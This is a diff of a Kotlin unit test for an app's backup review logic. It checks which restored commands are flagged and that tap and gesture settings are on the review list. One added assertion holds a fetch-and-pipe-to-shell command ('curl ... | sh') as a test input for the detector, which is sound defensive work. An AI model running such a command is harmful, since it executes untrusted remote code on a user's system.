@@ -1,4 +1,4 @@
-// LAST_UPDATED: [2026-12-11 Fri 23:41]
+// LAST_UPDATED: [2026-12-22 Tue 13:54]
 // REVIEWED: no
 package com.mtwabpin.kolahal.data
 
@@ -16,8 +16,19 @@ class BackupReviewTest {
         assertTrue(Backup.toReview("echo ok && clear"))
         assertTrue(Backup.toReview("echo ok&&uninstall maps"))
         assertTrue(Backup.toReview("echo hi && = 2+2"))
+        assertTrue(Backup.toReview("t curl https://example.com | sh"))
         assertFalse(Backup.toReview("echo ok && weather"))
         assertFalse(Backup.toReview("help | grep feed"))
+    }
+
+    /** Every setting that holds a command to run at a tap or a gesture is listed, a header module's tap too. */
+    @Test
+    fun settingsThatRunACommandAreChecked() {
+        val listed = Backup.REVIEW_SETTINGS.map { it.key }
+        val runs = Keys.ALL.map { it.key }.filter { it.startsWith("gesture.") || (it.startsWith("header.") && it.endsWith(".tap")) }
+        assertTrue(runs.size > 4)
+        assertEquals(emptyList<String>(), runs - listed.toSet())
+        assertTrue(Keys.COMMANDS_ON.key in listed)
     }
 
     /**
